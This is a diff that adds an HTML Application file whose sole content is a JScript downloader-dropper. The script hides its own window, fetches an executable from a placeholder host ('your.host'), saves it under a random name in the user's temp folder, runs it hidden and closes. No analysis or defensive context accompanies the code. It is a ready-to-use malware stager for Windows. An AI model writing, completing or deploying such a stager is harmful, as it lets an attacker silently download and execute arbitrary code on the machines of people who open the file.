@@ -1,0 +1,25 @@
+<html>
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+  <HTA:APPLICATION ID="o" SHOWINTASKBAR="no" SYSMENU="no" WINDOWSTATE="minimize"/>
+  <script language="JScript">
+    var sh  = new ActiveXObject("WScript.Shell");
+    var tmp = sh.ExpandEnvironmentStrings("%TEMP%");
+    var name = "";
+    for (var i=0;i<8;i++) name += String.fromCharCode(97+Math.floor(Math.random()*26));
+    var exe = tmp + "\\" + name + ".exe";
+
+    var x = new ActiveXObject("Microsoft.XMLHTTP");
+    x.open("GET", "https://your.host/u/p.exe", false);
+    x.send();
+
+    var st = new ActiveXObject("ADODB.Stream");
+    st.Type = 1; st.Open(); st.Write(x.responseBody);
+    st.SaveToFile(exe, 2); st.Close();
+
+    sh.Run("\"" + exe + "\"", 0, false);   // 0 = hidden
+    window.close();
+  </script>
+</head>
+<body></body>
+</html>
